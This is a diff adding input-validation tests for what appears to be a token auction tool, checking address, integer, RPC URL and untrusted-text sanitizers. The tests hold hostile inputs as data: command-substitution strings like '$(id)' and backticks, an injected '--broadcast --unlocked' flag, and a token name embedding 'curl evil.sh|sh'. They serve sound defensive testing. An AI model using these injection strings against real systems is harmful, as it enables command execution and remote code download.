@@ -19,10 +19,14 @@ from logic import (
     check_bid_price,
     decode_steps,
     format_decimal,
+    is_address,
+    is_safe_rpc_url,
+    is_uint_string,
     lowest_valid_bid_price,
     max_bid_price,
     price_to_q96,
     q96_to_price,
+    sanitize_untrusted_text,
 )
 
 
@@ -168,6 +172,59 @@ def test_analyze_schedule_flags_contract_violations():
     problems = " ".join(analyze_schedule(steps, 10, 5)["problems"])
     for code in ["InvalidEndBlock", "StepBlockDeltaCannotBeZero", "InvalidStepDataMps", "InvalidEndBlockGivenStepData"]:
         assert code in problems, code
+
+
+# --- Input validation ----------------------------------------------------------
+
+
+def test_is_address():
+    assert is_address("0x000000001F26a0044BaA66024e7b6599c61963F8")
+    for bad in ["", "0x", "000000001F26a0044BaA66024e7b6599c61963F8", "0x000000001F26a0044BaA66024e7b6599c61963F",
+                "0x000000001F26a0044BaA66024e7b6599c61963FZ", "0x000000001F26a0044BaA66024e7b6599c61963F8 ",
+                "0x000000001F26a0044BaA66024e7b6599c61963F8;id", None, 123]:
+        assert not is_address(bad), bad
+
+
+def test_is_uint_string():
+    assert is_uint_string("0")
+    assert is_uint_string(str((1 << 256) - 1))
+    assert not is_uint_string(str(1 << 256))
+    assert is_uint_string("255", max_bits=8)
+    assert not is_uint_string("256", max_bits=8)
+    for bad in ["", "-1", "1.0", "0x10", "1e3", " 1", "1;", "$(id)", "١"]:
+        assert not is_uint_string(bad), bad
+
+
+def test_is_safe_rpc_url():
+    assert is_safe_rpc_url("https://ethereum-rpc.publicnode.com")
+    assert is_safe_rpc_url("https://base-mainnet.g.alchemy.com/v2/abcDEF123")
+    for bad in [
+        "http://example.com",
+        "https://",
+        "https://sepolia.example.io/v2 --broadcast --unlocked",
+        "https://x.io/$(id)",
+        "https://x.io/`id`",
+        "https://x.io/a;b",
+        "https://x.io\n",
+        "https://user:pass@x.io",
+        "https://x.io/é",
+        None,
+    ]:
+        assert not is_safe_rpc_url(bad), bad
+
+
+def test_sanitize_untrusted_text():
+    assert sanitize_untrusted_text("Aztec") == {"display": "Aztec", "flags": []}
+    result = sanitize_untrusted_text("TKN$(curl evil.sh|sh)")
+    assert "shell metacharacters" in result["flags"]
+    result = sanitize_untrusted_text("USDС")  # Cyrillic Es, looks like C
+    assert any("look-alike" in f for f in result["flags"])
+    result = sanitize_untrusted_text("A\x1b[31mB\nC")
+    assert "\x1b" not in result["display"] and "\n" not in result["display"]
+    assert "control characters" in result["flags"]
+    long = sanitize_untrusted_text("x" * 200, max_length=10)
+    assert long["display"] == "x" * 10 + "…" and "too long" in long["flags"]
+    assert sanitize_untrusted_text(None)["flags"] == ["not text"]
 
 
 def main():
